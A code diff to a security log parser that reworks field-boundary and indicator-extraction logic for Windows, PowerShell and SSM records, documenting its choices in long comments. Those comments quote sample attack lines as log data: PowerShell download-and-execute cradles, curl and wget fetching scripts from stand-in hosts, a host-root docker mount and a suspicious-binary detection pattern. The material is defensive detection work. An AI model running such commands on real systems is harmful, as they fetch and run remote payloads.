@@ -845,7 +845,7 @@ export function parseAWSShieldSyslog(line: string): NormalizedLog | null {
 // ImagePath/ServiceFileName (which is a command line, not a bare path), and an
 // SSM Session Manager `command=`. All three used to terminate the value at the
 // first `;`, which is wrong: `;` is a statement separator INSIDE the value, not
-// a field delimiter. Verified against current HEAD before this change:
+// a field delimiter. Verified on the tree as it stood before that fix:
 //
 //   ScriptBlockText=$ErrorActionPreference='SilentlyContinue'; IEX (New-Object
 //     Net.WebClient).DownloadString('http://203.0.113.5/payload.ps1') UserName=CORP\jdoe
@@ -864,56 +864,156 @@ export function parseAWSShieldSyslog(line: string): NormalizedLog | null {
 // only `sudo bash -c 'cd /tmp`) and on 7045 ImagePath. `&&` happened to survive,
 // which is why an `&&` example read as if the field were whole.
 //
-// A value ends where the NEXT KEY begins. The terminators below are NAMED
-// sibling-key lookaheads rather than a generic `\s+[A-Z]\w*=`, because these
-// values are quoted shell and markup: a real 4698 TaskContent carries
-// `<Actions Context="Author">` and a real script block carries
-// `@{ Uri='http://…' }`, both of which a generic uppercase-key rule would cut
-// at — trading an under-claiming bug for an over-claiming one. The failure mode
-// of a named list is the safe direction: an UNLISTED trailing key gets swallowed
-// into the value (cosmetic, and every consumer of the value is length-bounded),
-// where a too-eager rule drops evidence. Both require the key to follow
-// whitespace and to be spelled `Key=` with no space, so `-Path C:\x` and `-eq`
-// cannot terminate a value.
+// A value ends where the NEXT KEY begins — and the hard part is telling a key
+// apart from an `=` sign that merely occurs inside the value. Two independent
+// rules are applied, and BOTH are load-bearing.
+//
+// RULE 1 — the candidate key name comes from a NAMED list, not a generic
+// `\s+[A-Z]\w*=`. These values are quoted shell and markup, and markup's own
+// attribute names look exactly like sibling fields. Measured on this tree over
+// real 4698 TaskContent blobs (captured value shown truncated):
+//
+//   generic key, NO anchor — the shape RULE 2 replaces
+//     <?xml version="1.0" …?><Task version="1.2" …>…  ->  "<?xml"
+//     <Task version="1.2"><Actions>…                  ->  "<Task"
+//   generic `[A-Z]\w*=` WITH the anchor of RULE 2
+//     <Task><Actions Context="Author"><Exec>…         ->  "<Task><Actions"
+//     <Task><Principals><Principal Id="Author">…      ->  "<Task><Principals><Principal"
+//   the named list below, with the anchor: every one of those blobs whole
+//
+// The anchor alone does not cover this because a task XML blob is often
+// whitespace-free end to end — one of the two 4698 corpus fixtures is — and a
+// whitespace-free remainder satisfies any well-formed-tail test. So the list
+// carries no markup attribute name: `version`, `xmlns`, `encoding`, `id` and
+// `Context` are all absent, and so is bare `Version`, even though NXLog does
+// emit a `Version=` System field. `EngineVersion`/`HostVersion` still terminate.
+//
+// RULE 2 — the candidate must be ANCHORED to the record's field grammar. A
+// named list ALONE is not the safe direction, which is what an earlier revision
+// of this comment claimed. Its key names are ordinary words (`user`, `target`,
+// `status`, `region`, `Task`, `Path`, `Domain`, `User`), and a LISTED name
+// occurring inside free text is a too-eager terminator that drops evidence in
+// exactly the way the `;` bug did. Measured on the version these two rules
+// replace, all through parseLogLine:
+//
+//   command=sudo env USER=root /bin/bash -c "curl … http://evil.example.com/p.sh"
+//        -> commandLine "sudo env",  iocs undefined
+//   command=export REGION=us-east-1 && curl … http://evil.example.com/p.sh
+//        -> commandLine "export",    iocs undefined
+//   ScriptBlockText=schtasks /create /tn Task=Upd /tr http://203.0.113.5/a.ps1 …
+//        -> scriptBlock "schtasks /create /tn",  iocs undefined
+//   ScriptBlockText=Start-Process @{ Path='C:\Windows\System32\cmd.exe' } …
+//        -> scriptBlock "Start-Process @{"
+//
+// So a candidate is accepted only when EVERYTHING from it to the end of the
+// line parses as the tail of a key=value record: a run of `Key=value` pairs
+// whose keys are all in the list and whose values contain no whitespace
+// (`_kvTailStarts` below). That is the transport's actual grammar — a shipper
+// emits its remaining fields and stops; it does not go back to free prose. A
+// `KEY=` sitting in the middle of a command line is followed by more command
+// line, so it fails the test, while the `UserName=CORP\jdoe` a 4104 really ends
+// with passes it.
+//
+// The whitespace-free value requirement in that test is what makes it work, and
+// it must not be relaxed. Measured on this tree: allow just the FINAL pair's
+// value to contain spaces, and `command=docker run -e user=root -v /:/host
+// alpine sh -c 'wget http://198.51.100.9/x.sh'` collapses to `docker run -e`
+// and `command=kubectl exec pod -- env user=root wget http://198.51.100.4/i.sh`
+// to `kubectl exec pod -- env` — the IOC is destroyed again. The price is
+// over-capture whenever a genuine trailing field has a spaced value
+// (`AccountName=NT AUTHORITY\SYSTEM`, `Message=Creating Scriptblock text`): the
+// value swallows it. That direction is cosmetic — every consumer is
+// length-bounded (500/2000 chars) and the extra text is really on the line, so
+// no indicator is invented — where the other direction destroys evidence.
+//
+// Boundary key names are matched CASE-SENSITIVELY. Windows shippers spell their
+// fields `UserName`/`SubjectUserName`/`ImagePath`/`AccountName` and the SSM
+// syslog rendering spells its own `session_id`/`target`/`user`/`status`, while
+// shell environment assignments are conventionally upper-case (`USER=`,
+// `REGION=`, `URL=`). Tightening the match can only remove candidates, which
+// can only move the cut later, which is the direction that keeps evidence. The
+// EMPTY-VALUE guard at the bottom of `_kvFreeText` stays case-INSENSITIVE for
+// the mirror reason: firing it too often returns `undefined`, and a missing
+// field beats a fabricated one.
 //
 // The separator is `\s{1,8}`, NOT `\s+`, and the bound is load-bearing. This
-// runs on the ingest hot path over attacker-authored text, and the lookahead is
-// retried at every character of the value as the lazy group grows. With `\s+`
-// the engine backtracks the whitespace run against every alternative at every
+// runs on the ingest hot path over attacker-authored text, and with `\s+` the
+// engine backtracks the whitespace run against every alternative at every
 // offset inside that run, so one long run of spaces costs O(run² × branches).
-// Measured with a cut-down 6-branch version of this list on a script block
-// padded with N spaces — the Windows list below has 37 top-level branches, so
-// it is worse:
+// Measured on THIS tree, one whole `parseWindowsPowerShellEvent` call on a 4104
+// whose script block is padded with N spaces before a non-key token, with the
+// real 37-branch Windows list below:
 //
 //   N          1000    2000    4000    8000   16000
-//   \s+        1.53    5.01   25.86   79.16  335.91 ms   (quadratic)
-//   \s{1,8}    0.25    0.12    0.27    0.54    1.06 ms   (linear)
+//   \s+        1.40    5.15   20.03   81.12  315.60 ms   (quadratic)
+//   \s{1,8}    0.12    0.13    0.27    0.52    1.02 ms   (linear)
 //
 // 16 000 is inside parseLogLine's 16 KB line budget, so `\s+` would let one
 // padded line stall the single-threaded ingest loop for a third of a second.
 // A bounded quantifier caps the retries per position at 8; 8 covers any
 // column-aligned rendering these shippers produce.
 //
-// Bare `Version` is deliberately NOT in the Windows list even though NXLog
-// emits a `Version=` System field. A real 4698 TaskContent opens with
-// `<?xml version="1.0"?><Task version="1.2" …>`, and the match is
-// case-insensitive, so listing it cut every scheduled-task blob down to
-// `<Task` — an over-claiming terminator is exactly the failure this list is
-// shaped to avoid, and `EngineVersion`/`HostVersion` still terminate. The other
-// attribute names that appear in task XML (`xmlns`, `encoding`, `id`,
-// `Context`) are absent for the same reason.
 // Stump Industries, LLC
 const _WIN_KV_NEXT_FIELD =
   String.raw`(?:EventID|EventRecordID|EventType|EventTime|Channel|Category|Keywords|Level|Opcode|Task|RecordNumber|Severity(?:Value)?|SourceName|Provider(?:Name|Guid)|Computer(?:Name)?|Hostname|TimeCreated|ProcessID|ThreadID|Domain|Message(?:Number|Total)?|ScriptBlock(?:Id|Text)|Path|ScriptName|User(?:Name|Id|ID)?|Host(?:Name|Application|Version|Id)|EngineVersion|RunspaceId|PipelineId|Command(?:Name|Type|Path|Line)?|Service(?:Name|FileName|Type|StartType|Account)|StartType|ImagePath|AccountName|Task(?:Name|Content)|Subject(?:UserName|UserSid|DomainName|LogonId)|Target(?:UserName|DomainName))`;
 const _SSM_NEXT_FIELD =
   String.raw`(?:session(?:_id)?|target|instance(?:_id)?|user|status|outcome|started?|ended?|duration|region|account(?:_id)?|document(?:_name)?|command)`;
 
+const _ONE_WS = /\s/;
+// One compiled set per distinct key list — there are two — instead of rebuilding
+// them on every parsed line.
+const _kvRegexCache = new Map<string, { boundary: RegExp; segment: RegExp; head: RegExp }>();
+function _kvRegexes(nextKeys: string) {
+  let r = _kvRegexCache.get(nextKeys);
+  if (!r) {
+    r = {
+      // Candidate boundary: a bounded whitespace run followed by a listed key.
+      boundary: new RegExp(`\\s{1,8}(?:${nextKeys})=`, "g"),
+      // One field of the record tail: a listed key, a whitespace-free value, and
+      // nothing but the run of whitespace that introduces the next candidate.
+      segment: new RegExp(`^(?:${nextKeys})=\\S*\\s*$`),
+      head: new RegExp(`^(?:${nextKeys})=`, "i"),
+    };
+    _kvRegexCache.set(nextKeys, r);
+  }
+  return r;
+}
+
+// Index in `rest` of the whitespace introducing the earliest candidate key from
+// which the remainder of the line is a well-formed key=value tail, or -1 when
+// there is none. Cost is linear in `rest`: one bounded scan for candidates, then
+// one segment test per candidate over a partition of the same string, evaluated
+// right to left so each test is O(segment) and never re-reads the tail.
+function _kvTailStarts(rest: string, nextKeys: string): number {
+  const { boundary, segment } = _kvRegexes(nextKeys);
+  boundary.lastIndex = 0;
+  const wsAt: number[] = [];
+  const keyAt: number[] = [];
+  for (let m = boundary.exec(rest); m; m = boundary.exec(rest)) {
+    let ws = 0;
+    while (ws < m[0].length && _ONE_WS.test(m[0][ws])) ws++;
+    wsAt.push(m.index);
+    keyAt.push(m.index + ws);
+  }
+  let tailOk = true;
+  let first = -1;
+  for (let i = wsAt.length - 1; i >= 0; i--) {
+    const end = i + 1 < wsAt.length ? wsAt[i + 1] : rest.length;
+    tailOk = tailOk && segment.test(rest.slice(keyAt[i], end));
+    first = tailOk ? wsAt[i] : first;
+    if (!tailOk) break;
+  }
+  return first;
+}
+
 function _kvFreeText(line: string, keyPattern: string, nextKeys: string): string | undefined {
-  const m = line.match(new RegExp(
-    `${keyPattern}[=:\\s]+([\\s\\S]*?)(?=\\s{1,8}(?:${nextKeys})=|$)`, "i"));
+  const open = line.match(new RegExp(`${keyPattern}(?<sep>[=:\\s]+)`, "i"));
+  if (!open || open.index === undefined) return undefined;
+  const rest = line.slice(open.index + open[0].length);
+  const cut = _kvTailStarts(rest, nextKeys);
   // A trailing `,` or `;` left over when the next key was comma-separated
   // belongs to the line, not to the value.
-  const v = m?.[1]?.trim().replace(/[,;]$/, "").trim();
+  const v = (cut < 0 ? rest : rest.slice(0, cut)).trim().replace(/[,;]$/, "").trim();
   if (!v) return undefined;
   // `[=:\s]+` is greedy, so on an EMPTY value (`ScriptBlockText= UserName=jdoe`)
   // it swallows the separating space and the capture starts on the NEXT key —
@@ -921,30 +1021,48 @@ function _kvFreeText(line: string, keyPattern: string, nextKeys: string): string
   // front of it any more. Without this guard the parser reports `UserName=jdoe`
   // as the script block: a fabricated value in the field a full-script rule
   // reads, which is worse than the empty field the truncating version produced.
-  if (new RegExp(`^(?:${nextKeys})=`, "i").test(v)) return undefined;
+  //
+  // The guard is conditioned on the separator having CONTAINED that whitespace,
+  // because otherwise it is the same too-eager terminator as the boundary list,
+  // just at offset 0 of the value. `command=USER=root sudo curl …http://…` and
+  // `command=REGION=eu-west-1 make deploy` are ordinary shell, and an
+  // unconditional guard threw the whole value — command line and URL — away.
+  // A separator of exactly `=` or `:` is a value that begins with an
+  // assignment; only a separator that swallowed whitespace can be an empty
+  // field followed by the next key.
+  if (_ONE_WS.test(open.groups?.sep ?? "") && _kvRegexes(nextKeys).head.test(v)) return undefined;
   return v;
 }
 
 // ── Bounding the IOC sweep over attacker-authored text ──────────────────────
 //
 // These three values are written by whoever wrote the log line — a script block
-// is literally whatever the adversary chose to run — and `_extractIOCsFromMessage`
-// is superlinear in the number of hash-shaped tokens it sees: it re-spreads a
-// growing Set per hash match and compiles a fresh JA3-label probe regex per md5
-// candidate, each scanning the whole text. Sweeping the untruncated value instead
-// of the old ~132-byte message cut therefore moved a real cost. Measured on this
-// tree over a hash-dense script block, 30 warm iterations:
+// is literally whatever the adversary chose to run — so the sweep over them is
+// sized by the attacker. `_extractIOCsFromMessage` in server/parsers/common.ts is
+// LINEAR on this tree: it keeps a `hashSuffix` Set instead of re-spreading one,
+// makes a single `/g` JA3 pass, and stops at `_IOC_MAX` = 32 indicators.
+// Measured here, 30 warm iterations, hash-dense text (the worst shape for it),
+// spread over four runs:
 //
-//   _extractIOCsFromMessage(  132 B, the old message cut)   0.018 ms
-//   _extractIOCsFromMessage( 4096 B, this cap)              1.27  ms
-//   _extractIOCsFromMessage(16367 B, the whole block)      12.53  ms
+//   _extractIOCsFromMessage(  132 B)   0.011 - 0.018 ms
+//   _extractIOCsFromMessage( 4096 B)   0.202 - 0.222 ms
+//   _extractIOCsFromMessage(16367 B)   0.847 - 0.991 ms
 //
-// End to end, a 16 KB hash-dense 4104 through parseLogLine costs 4.37 ms/event
-// with this cap against 2.30 ms/event for a same-size 4104 with no hashes in it
-// — so what an attacker can add by choosing the CONTENT of a script block is
-// now ~2 ms, where sweeping the whole block let them add ~12 ms on the
-// single-threaded ingest path. parseLogLine's `_MAX_PARSE_BYTES` = 16 KB line
-// cap was the only thing bounding it before.
+// An earlier revision capped this at 4096 B, justified by a 12.53 ms figure for
+// the 16 KB case. That number was measured against a superlinear version of the
+// extractor that no longer exists; on this tree the cap buys ~0.7 ms out of the
+// 3.8 - 4.3 ms a 16 KB hash-dense 4104 costs end to end through parseLogLine.
+// And it was not free: an ORDINARY >4 KB script block with its URL past 4096 —
+// well inside parseLogLine's `_MAX_PARSE_BYTES` = 16 KB, and the normal shape of
+// minified or obfuscated PowerShell — yielded no indicator at all. Sub-millisecond
+// is not worth a silent miss, so the bound is now the line budget itself and
+// every URL parseLogLine can hand these parsers is swept.
+//
+// It stays a bound rather than being deleted because these parsers are exported:
+// a direct caller (a re-parse, a unit test, a future batch path) is not behind
+// parseLogLine's 16 KB line cut, and an unbounded blob must not reach the sweep.
+// On the parseLogLine path the value is always a substring of an already-capped
+// line, so this returns it unchanged.
 //
 // The CUT POINT matters as much as the cap. Slicing mid-token would publish
 // `url:http://203.0....` as an indicator — a host that does not exist — which is
@@ -953,7 +1071,7 @@ function _kvFreeText(line: string, keyPattern: string, nextKeys: string): string
 // the window contains no such character the value is one unsplittable blob;
 // leave it out of the sweep rather than emit a truncated indicator, because a
 // fabricated IOC is worse than a missing one.
-const _IOC_SWEEP_MAX = 4096;
+const _IOC_SWEEP_MAX = 16384;
 function _iocSweepText(value: string): string {
   if (value.length <= _IOC_SWEEP_MAX) return value;
   // Greedy prefix up to the LAST safe cut character inside the window.
@@ -1384,46 +1502,60 @@ export function parseWindowsPersistence(line: string): NormalizedLog | null {
   if (!serviceName && !taskName) return null;
   const desc = WIN_EVENT_MAP[eid ?? ""]?.desc ?? `Windows Event ${eid}`;
   const isSuspicious = /powershell|cmd\.exe|wscript|cscript|mshta|regsvr32|rundll32|bitsadmin|certutil/i.test(imagePath ?? taskContent ?? "");
-  // WHICH of these two payloads this parser actually gets to see is not what an
-  // earlier revision of this comment claimed, and it is worth being exact,
-  // because it decides which sweep is real code and which is decoration.
-  // Re-verified against current HEAD by running each shape through parseLogLine:
+  // WHICH shapes actually reach this function is narrower than any earlier
+  // revision of this comment admitted, and it decides which of the code below is
+  // live. Re-verified on this tree by running each line through parseLogLine:
   //
-  //   `Windows EventID=7045 ServiceName=EvilSvc ImagePath=…`   -> parserUsed "windows"
-  //   `MSWinEventLog … EventID=7045 ServiceName=… ImagePath=…` -> parserUsed "windows"
-  //   `<134>Aug 18 … EventID=7045 ServiceName=… ImagePath=…`   -> parserUsed "windows"
-  //   `EventID=4697 ServiceFileName=… SubjectUserName=jdoe`    -> parserUsed "windows"
-  //   `EventID=4698 TaskName=\Updater TaskContent=<Exec>…`     -> parserUsed "parseWindowsPersistence"
+  //   EventID=7045 ServiceName=EvilSvc ImagePath=…                -> "windows"
+  //   MSWinEventLog … EventID=7045 ServiceName=… ImagePath=…      -> "windows"
+  //   <134>… EventID=7045 ServiceName=… ImagePath=…               -> "windows"
+  //   EventID=7040 ServiceName=WinDefend StartType=disabled       -> "windows"
+  //   EventID=4697 ServiceFileName=… SubjectUserName=jdoe         -> "windows"
+  //   EventID=4698 TaskName=… SubjectUserName=jdoe TaskContent=…  -> "windows"
+  //   EventID=4698 Computer=WS-01 TaskName=… TaskContent=…        -> "windows"
+  //   EventID=4698 TaskName=… SubjectDomainName=CORP TaskContent= -> "windows"
+  //   realistic NXLog / Snare / WEF-syslog 4698                   -> "windows"
+  //   EventID=4698 TaskName=\Updater TaskContent=<Exec>…          -> "parseWindowsPersistence"
+  //   EventID=4698 Hostname=WS-01 TaskName=… TaskContent=…        -> "parseWindowsPersistence"
   //
-  // The rule behind that: logParsers.ts only offers this specialist a line that
-  // carries `ServiceName=`, `TaskName=`, `ImagePath=` or `ServiceFileName=`, and
-  // three of those four key names are themselves WIN_PROVENANCE markers
-  // (pack01-cef.ts, "Service Control Manager" group). The generic Windows
-  // handler is dispatched ~6000 lines earlier in the same chain on
-  // EventID + WIN_PROVENANCE, so every service shape is already claimed by the
-  // time this function is reached. What survives to here is the scheduled-task
-  // shape identified by `TaskName=` alone — and on that shape `imagePath` is by
-  // construction absent, which made an imagePath-only IOC sweep unreachable in
-  // every line that can arrive.
+  // `ImagePath`, `ServiceName`, `ServiceFileName`, `Computer=`,
+  // `(Target|Subject)UserName`, `(Target|Subject)DomainName`,
+  // `Channel=Security` and the `MSWinEventLog`/`im_msvistalog` banners are all
+  // WIN_PROVENANCE markers (pack01-cef.ts), and parseWindowsEventLog is
+  // dispatched thousands of lines earlier in the chain on
+  // EventID + WIN_PROVENANCE. `TaskName`, `TaskContent` and bare `Hostname=`
+  // are not markers. So the only line that reaches this function is a
+  // 4698/4699/4700/4701/4702 carrying `TaskName=` and not one marker — and
+  // Security 4698 has `SubjectUserName` among its mandatory fields, so no real
+  // shipper emits that line. In production this parser is unreached: the
+  // `taskContent` sweep, the `fields.commandLine` and the `task=` message
+  // addition below are correct on the two shapes above and reached only by them.
   //
-  // So sweep `taskContent` as well. That blob is the task's own action —
+  // The 7045 half of the gap is CLOSED, just not here. parseWindowsEventLog now
+  // lifts ImagePath/ServiceFileName into `commandLine` and sweeps it, so
+  // `EventID=7045 ServiceName=EvilSvc ImagePath=%COMSPEC% /c powershell …
+  // DownloadString('http://203.0.113.9/a.ps1')` — the canonical Cobalt Strike /
+  // PsExec service install, T1543.003 — arrives as parserUsed "windows" with
+  // `iocs=["url:http://203.0.113.9/a.ps1"]` and `fields.commandLine` set
+  // (verified on this tree).
+  //
+  // The 4698 half is still OPEN and cannot be closed from this file. On a
+  // realistic 4698 parseWindowsEventLog pushes only `taskName`; it never reads
+  // `TaskContent`, and its `commandLine` fallback is the service image, so a
+  // scheduled task created to stage a payload still arrives with no indicator
+  // and no command text — nothing for an analyst to pivot on but rawLine. The
+  // live path needs ONE of these two, both outside this file:
+  //   1. register this function in `WIN_SPECIALIST` (pack01-cef.ts) for
+  //      4697/4698/4699/4700/4701/4702/7040/7045, the same hand-off 4104 and
+  //      4662 already get; or
+  //   2. teach parseWindowsEventLog to read `TaskContent` into `commandLine` and
+  //      sweep it exactly as it already sweeps the service image.
+  // Option 1 also makes the `imagePath` handling below live for 7045/4697.
+  //
+  // The blob this function sweeps is the task's own action —
   // `<Command>powershell.exe</Command><Arguments>-nop -c "IEX(…DownloadString(
   // 'http://…'))"</Arguments>` — i.e. exactly where a 4698 persistence entry
-  // hides its download, and until now it was read once for `isSuspicious` and
-  // then discarded: not in `message`, not in `fields`, not in `iocs`. A
-  // scheduled task created to stage a payload therefore produced a
-  // level-`error` record with no indicator and no command text on it at all,
-  // leaving an analyst nothing to pivot on but rawLine.
-  //
-  // The 7045 gap is real and is NOT fixed here, because it cannot be: closing
-  // it means either reordering dispatch in server/logParsers.ts or teaching the
-  // generic Windows parser in pack01-cef.ts to sweep ImagePath, and today
-  // neither emits an indicator for
-  // `ImagePath=%COMSPEC% /c powershell … DownloadString('http://…')` — the
-  // canonical Cobalt Strike / PsExec service install, T1543.003. The `imagePath`
-  // handling here is kept, not because a service install currently reaches it,
-  // but because this is an exported parser: it is correct on the shape it
-  // documents and becomes live the moment the shadowing above it is resolved.
+  // hides its download.
   const persistPayload = [imagePath, taskContent].filter(Boolean).join(" ");
   const persistHeader = `Windows [EID ${eid}] ${desc}: ${serviceName ?? taskName ?? "?"} user=${user ?? "?"}`;
   const persistIocs = _extractIOCsFromMessage(
